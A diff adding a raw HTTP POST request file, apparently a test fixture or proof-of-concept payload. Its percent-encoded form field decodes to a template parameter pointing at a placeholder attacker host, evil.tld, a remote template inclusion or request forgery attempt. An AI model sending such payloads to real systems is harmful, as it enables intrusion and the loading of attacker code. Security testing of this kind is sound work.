@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 88
+Connection: close
+
+url=%74%65%6D%70%6C%61%74%65%3D%68%74%74%70%3A%2F%2F%65%76%69%6C%2E%74%6C%64%2F%74%70%6C
